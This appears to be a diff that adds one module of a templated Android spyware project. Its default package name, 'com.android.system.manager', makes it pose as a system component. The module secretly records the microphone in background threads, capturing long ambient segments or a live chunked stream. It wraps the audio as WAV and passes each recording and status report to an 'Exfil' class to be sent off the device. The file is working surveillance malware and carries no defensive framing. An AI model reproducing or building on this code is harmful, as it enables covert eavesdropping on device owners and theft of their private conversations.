@@ -1,0 +1,192 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+import android.content.pm.PackageManager;
+import android.media.AudioFormat;
+import android.media.AudioRecord;
+import android.media.MediaRecorder;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.io.ByteArrayOutputStream;
+import java.io.File;
+import java.io.FileInputStream;
+import java.io.FileOutputStream;
+import java.util.concurrent.atomic.AtomicBoolean;
+
+public class AmbientAudio {
+    private static final int SAMPLE_RATE = 16000;
+    private static final int CHANNEL = AudioFormat.CHANNEL_IN_MONO;
+    private static final int ENCODING = AudioFormat.ENCODING_PCM_16BIT;
+
+    private static final AtomicBoolean ambientActive = new AtomicBoolean(false);
+    private static final AtomicBoolean liveActive = new AtomicBoolean(false);
+    private static Thread ambientThread;
+    private static Thread liveThread;
+    private static int segmentMinutes = 5;
+
+    public static void startAmbient(Context ctx, int durationSec, int segMin) {
+        if (ambientActive.get()) return;
+        if (!hasMicPerm(ctx)) { Exfil.send("AMBIENT", "no_mic_permission"); return; }
+        if (segMin > 0) segmentMinutes = segMin;
+        final int totalSec = durationSec > 0 ? durationSec : 3600;
+        final Context appCtx = ctx.getApplicationContext();
+
+        ambientThread = new Thread(() -> {
+            ambientActive.set(true);
+            Exfil.send("AMBIENT", "started:" + totalSec + "s seg=" + segmentMinutes + "m");
+            long endTime = System.currentTimeMillis() + totalSec * 1000L;
+            int segNum = 0;
+
+            while (ambientActive.get() && System.currentTimeMillis() < endTime) {
+                long segEnd = Math.min(
+                    System.currentTimeMillis() + segmentMinutes * 60_000L,
+                    endTime);
+                byte[] pcm = recordSegment(segEnd);
+                if (pcm != null && pcm.length > 0) {
+                    byte[] wav = wavHeader(pcm);
+                    Exfil.send("AMBIENT_SEG", String.valueOf(segNum));
+                    Exfil.send("AMBIENT_DATA", wav);
+                    segNum++;
+                }
+            }
+
+            ambientActive.set(false);
+            Exfil.send("AMBIENT", "done:segments=" + segNum);
+        }, "ambient-rec");
+        ambientThread.setDaemon(true);
+        ambientThread.start();
+    }
+
+    public static void stopAmbient() {
+        ambientActive.set(false);
+        if (ambientThread != null) ambientThread.interrupt();
+        Exfil.send("AMBIENT", "stopped");
+    }
+
+    public static void startLive(Context ctx) {
+        if (liveActive.get()) return;
+        if (!hasMicPerm(ctx)) { Exfil.send("LIVE_AUDIO", "no_mic_permission"); return; }
+
+        liveThread = new Thread(() -> {
+            liveActive.set(true);
+            Exfil.send("LIVE_AUDIO", "started");
+
+            int bufSize = AudioRecord.getMinBufferSize(SAMPLE_RATE, CHANNEL, ENCODING);
+            if (bufSize <= 0) bufSize = 4096;
+
+            AudioRecord ar = null;
+            try {
+                ar = new AudioRecord(MediaRecorder.AudioSource.MIC,
+                    SAMPLE_RATE, CHANNEL, ENCODING, bufSize * 4);
+                if (ar.getState() != AudioRecord.STATE_INITIALIZED) {
+                    Exfil.send("LIVE_AUDIO", "init_failed");
+                    liveActive.set(false);
+                    return;
+                }
+                ar.startRecording();
+
+                byte[] tmp = new byte[bufSize];
+                int chunkCount = 0;
+                int samplesPerChunk = SAMPLE_RATE * 2;
+
+                ByteArrayOutputStream chunk = new ByteArrayOutputStream();
+
+                while (liveActive.get()) {
+                    int n = ar.read(tmp, 0, tmp.length);
+                    if (n > 0) {
+                        chunk.write(tmp, 0, n);
+                        if (chunk.size() >= samplesPerChunk) {
+                            byte[] pcm = chunk.toByteArray();
+                            chunk.reset();
+                            byte[] wav = wavHeader(pcm);
+                            Exfil.send("LIVE_CHUNK", wav);
+                            chunkCount++;
+                        }
+                    }
+                }
+
+                if (chunk.size() > 0) {
+                    byte[] wav = wavHeader(chunk.toByteArray());
+                    Exfil.send("LIVE_CHUNK", wav);
+                    chunkCount++;
+                }
+
+                ar.stop();
+                ar.release();
+                Exfil.send("LIVE_AUDIO", "done:chunks=" + chunkCount);
+            } catch (Exception e) {
+                Exfil.send("LIVE_AUDIO", "error:" + e.getMessage());
+                if (ar != null) { try { ar.release(); } catch (Exception ignored) {} }
+            }
+            liveActive.set(false);
+        }, "live-audio");
+        liveThread.setDaemon(true);
+        liveThread.start();
+    }
+
+    public static void stopLive() {
+        liveActive.set(false);
+        if (liveThread != null) liveThread.interrupt();
+    }
+
+    private static byte[] recordSegment(long endMs) {
+        int bufSize = AudioRecord.getMinBufferSize(SAMPLE_RATE, CHANNEL, ENCODING);
+        if (bufSize <= 0) bufSize = 4096;
+
+        AudioRecord ar = null;
+        try {
+            ar = new AudioRecord(MediaRecorder.AudioSource.MIC,
+                SAMPLE_RATE, CHANNEL, ENCODING, bufSize * 4);
+            if (ar.getState() != AudioRecord.STATE_INITIALIZED) {
+                if (ar != null) ar.release();
+                return null;
+            }
+            ar.startRecording();
+
+            ByteArrayOutputStream buf = new ByteArrayOutputStream();
+            byte[] tmp = new byte[bufSize];
+            while (ambientActive.get() && System.currentTimeMillis() < endMs) {
+                int n = ar.read(tmp, 0, tmp.length);
+                if (n > 0) buf.write(tmp, 0, n);
+            }
+
+            ar.stop();
+            ar.release();
+            return buf.toByteArray();
+        } catch (Exception e) {
+            if (ar != null) { try { ar.release(); } catch (Exception ignored) {} }
+            return null;
+        }
+    }
+
+    private static boolean hasMicPerm(Context ctx) {
+        return ctx.checkSelfPermission("android.permission.RECORD_AUDIO")
+            == PackageManager.PERMISSION_GRANTED;
+    }
+
+    public static boolean isAmbientActive() { return ambientActive.get(); }
+    public static boolean isLiveActive() { return liveActive.get(); }
+
+    public static String status() {
+        return "ambient=" + ambientActive.get()
+            + " live=" + liveActive.get()
+            + " seg_min=" + segmentMinutes;
+    }
+
+    private static byte[] wavHeader(byte[] pcm) {
+        int dl = pcm.length;
+        int tl = dl + 44;
+        int br = SAMPLE_RATE * 2;
+        byte[] w = new byte[tl];
+        w[0]='R';w[1]='I';w[2]='F';w[3]='F'; le32(w,4,tl-8);
+        w[8]='W';w[9]='A';w[10]='V';w[11]='E';
+        w[12]='f';w[13]='m';w[14]='t';w[15]=' '; le32(w,16,16); le16(w,20,1); le16(w,22,1);
+        le32(w,24,SAMPLE_RATE); le32(w,28,br); le16(w,32,2); le16(w,34,16);
+        w[36]='d';w[37]='a';w[38]='t';w[39]='a'; le32(w,40,dl);
+        System.arraycopy(pcm, 0, w, 44, dl);
+        return w;
+    }
+    private static void le32(byte[] b, int o, int v) { b[o]=(byte)v;b[o+1]=(byte)(v>>8);b[o+2]=(byte)(v>>16);b[o+3]=(byte)(v>>24); }
+    private static void le16(byte[] b, int o, int v) { b[o]=(byte)v;b[o+1]=(byte)(v>>8); }
+}
